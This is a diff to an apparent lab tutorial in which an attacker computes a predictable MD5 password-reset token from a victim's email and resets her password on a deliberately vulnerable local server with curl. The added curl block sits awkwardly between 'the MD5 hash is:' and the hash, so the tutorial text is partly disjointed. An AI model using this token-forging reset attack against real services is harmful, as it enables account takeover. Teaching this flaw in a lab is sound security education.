@@ -43,6 +43,12 @@ Roger doesn't need to interact with the server yet. He knows the system uses a w
 
 You can generate the same MD5 hash using an online tool or a command-line utility. For `karen@example.com`, the MD5 hash is:
 
+```bash
+curl -X POST http://127.0.0.1:8080/secure/forgot-password \
+-H "Content-Type: application/json" \
+-d '{"email": "karen@example.com"}'
+```
+
 `55A898A889354467C4A4244242131235` (Note: Your hash may be lowercase, which also works).
 
 ### Step 2: Roger Resets Karen's Password
@@ -52,9 +58,10 @@ Now, Roger uses the token he calculated to directly call the password reset endp
 Open a **new terminal** and run the following `curl` command:
 
 ```bash
-curl -X POST [http://127.0.0.1:8080/vulnerable/reset-password](http://127.0.0.1:8080/vulnerable/reset-password) \
+curl -X POST http://127.0.0.1:8080/vulnerable/reset-password \
 -H "Content-Type: application/json" \
 -d '{
     "token": "55a898a889354467c4a4244242131235",
     "new_password": "lights_off_forever"
 }'
+```
